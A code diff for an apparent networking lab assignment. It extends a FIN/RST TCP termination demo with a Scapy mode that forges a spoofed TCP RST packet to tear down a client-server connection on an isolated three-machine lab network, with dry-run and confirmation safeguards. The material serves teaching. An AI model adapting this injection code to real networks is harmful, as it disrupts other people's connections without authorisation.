@@ -1,4 +1,7 @@
-"""Compare FIN and RST TCP termination in a local environment."""
+
+"""Compare FIN/RST TCP termination and simulate a TCP RST injection
+in an isolated three-machine laboratory.
+"""
 
 import argparse
 import socket
@@ -11,6 +14,12 @@ HOST = "127.0.0.1"
 TIMEOUT = 3.0
 PING = b"PING\n"
 ACK = b"ACK\n"
+
+# Addresses defined by the TP. Keep this allowlist restrictive.
+CLIENT_IP = "10.10.0.10"
+SERVER_IP = "10.10.0.20"
+ATTACKER_IP = "10.10.0.30"
+SERVER_PORT = 9000
 
 
 class CloseMode(Enum):
@@ -105,26 +114,17 @@ def run_experiment(mode: CloseMode) -> CloseMode:
             return observe_peer_close(client)
 
 
-def main() -> None:
-    parser = argparse.ArgumentParser(description=__doc__)
-
-    parser.add_argument(
-        "--mode",
-        choices=("fin", "rst", "both"),
-        default="both",
-        help="Select the TCP termination mode to demonstrate.",
-    )
-
-    args = parser.parse_args()
-
+def run_local_experiments(mode: str) -> None:
     modes = (
         tuple(CloseMode)
-        if args.mode == "both"
-        else (CloseMode(args.mode),)
+        if mode == "both"
+        else (CloseMode(mode),)
     )
 
     if CloseMode.RST in modes and not sys.platform.startswith("linux"):
-        parser.error("The RST demonstration is designed for Linux.")
+        raise RuntimeError(
+            "The local RST demonstration is designed for Linux."
+        )
 
     for expected in modes:
         observed = run_experiment(expected)
@@ -141,6 +141,203 @@ def main() -> None:
         )
 
         print(f"{observed.name}: {description}")
+
+
+# ---------------------------------------------------------------------
+# New TP functionality: forged RST packet using Scapy
+# ---------------------------------------------------------------------
+
+def validate_injection_arguments(
+    client_port: int,
+    sequence: int,
+) -> None:
+    if not 1 <= client_port <= 65535:
+        raise ValueError("The client port must be between 1 and 65535.")
+
+    if not 0 <= sequence <= 0xFFFFFFFF:
+        raise ValueError("The TCP sequence number must be a 32-bit value.")
+
+
+def build_rst_packet(
+    client_port: int,
+    sequence: int,
+    sequence_mode: str,
+):
+    """Build one RST packet imitating the server defined by the TP."""
+
+    try:
+        from scapy.all import IP, TCP
+    except ImportError as exc:
+        raise RuntimeError(
+            "Scapy is required for injection. Install it with: "
+            "python3 -m pip install scapy"
+        ) from exc
+
+    validate_injection_arguments(client_port, sequence)
+
+    if sequence_mode == "wrong":
+        # Deliberately alter the observed sequence number for comparison.
+        sequence = (sequence + 1) & 0xFFFFFFFF
+
+    return (
+        IP(src=SERVER_IP, dst=CLIENT_IP)
+        / TCP(
+            sport=SERVER_PORT,
+            dport=client_port,
+            flags="R",
+            seq=sequence,
+        )
+    )
+
+
+def run_injection(
+    client_port: int,
+    sequence: int,
+    sequence_mode: str,
+    interface: str,
+    send_packet: bool,
+    confirm_isolated_lab: bool,
+) -> None:
+    if not sys.platform.startswith("linux"):
+        raise RuntimeError(
+            "The Scapy injection mode must be run from Linux "
+            "on machine M (10.10.0.30)."
+        )
+
+    if not send_packet:
+        print("Preparation only: no packet will be sent.")
+
+    if send_packet and not confirm_isolated_lab:
+        raise RuntimeError(
+            "Sending requires --confirm-isolated-lab."
+        )
+
+    try:
+        from scapy.all import get_if_addr, send
+    except ImportError as exc:
+        raise RuntimeError(
+            "Scapy is required. Install it with: "
+            "python3 -m pip install scapy"
+        ) from exc
+
+    interface_ip = get_if_addr(interface)
+
+    if interface_ip != ATTACKER_IP:
+        raise RuntimeError(
+            f"Interface {interface!r} has address {interface_ip!r}; "
+            f"expected {ATTACKER_IP}."
+        )
+
+    packet = build_rst_packet(
+        client_port,
+        sequence,
+        sequence_mode,
+    )
+
+    print("\n--- TCP RST packet ---")
+    print(f"Source      : {SERVER_IP}:{SERVER_PORT} (impersonated)")
+    print(f"Destination : {CLIENT_IP}:{client_port}")
+    print(f"Sequence    : {packet[TCP].seq}")
+    print(f"Mode        : {sequence_mode}")
+    print(f"Interface   : {interface}")
+    print(packet.summary())
+
+    if not send_packet:
+        print("\nDry run complete. Nothing was transmitted.")
+        return
+
+    print("\nSending one RST packet in the isolated lab...")
+    send(packet, iface=interface, count=1, verbose=False)
+    print("Packet transmission requested.")
+    print(
+        "Important: transmission does not prove that the client "
+        "accepted the RST. Verify the connection and Wireshark capture."
+    )
+
+
+# ---------------------------------------------------------------------
+# Command-line interface
+# ---------------------------------------------------------------------
+
+def main() -> None:
+    parser = argparse.ArgumentParser(description=__doc__)
+
+    parser.add_argument(
+        "--mode",
+        choices=("fin", "rst", "both", "inject"),
+        default="both",
+        help="FIN/RST local demonstration or TP injection mode.",
+    )
+
+    # Parameters used only with --mode inject.
+    parser.add_argument(
+        "--client-port",
+        type=int,
+        help="Ephemeral TCP port of client A, observed in Wireshark.",
+    )
+
+    parser.add_argument(
+        "--seq",
+        type=int,
+        help="Absolute ACK number observed in an A-to-B packet.",
+    )
+
+    parser.add_argument(
+        "--sequence-mode",
+        choices=("expected", "wrong"),
+        default="expected",
+        help="Use the observed sequence or an intentionally incorrect one.",
+    )
+
+    parser.add_argument(
+        "--iface",
+        help="Network interface on machine M (10.10.0.30).",
+    )
+
+    parser.add_argument(
+        "--send",
+        action="store_true",
+        help="Actually transmit the RST packet; otherwise perform a dry run.",
+    )
+
+    parser.add_argument(
+        "--confirm-isolated-lab",
+        action="store_true",
+        help="Confirm that the three machines are on an isolated lab network.",
+    )
+
+    args = parser.parse_args()
+
+    if args.mode == "inject":
+        missing = [
+            name
+            for name, value in (
+                ("--client-port", args.client_port),
+                ("--seq", args.seq),
+                ("--iface", args.iface),
+            )
+            if value is None
+        ]
+
+        if missing:
+            parser.error(
+                "Injection mode requires: " + ", ".join(missing)
+            )
+
+        try:
+            run_injection(
+                client_port=args.client_port,
+                sequence=args.seq,
+                sequence_mode=args.sequence_mode,
+                interface=args.iface,
+                send_packet=args.send,
+                confirm_isolated_lab=args.confirm_isolated_lab,
+            )
+        except (RuntimeError, ValueError) as exc:
+            parser.error(str(exc))
+
+    else:
+        run_local_experiments(args.mode)
 
 
 if __name__ == "__main__":
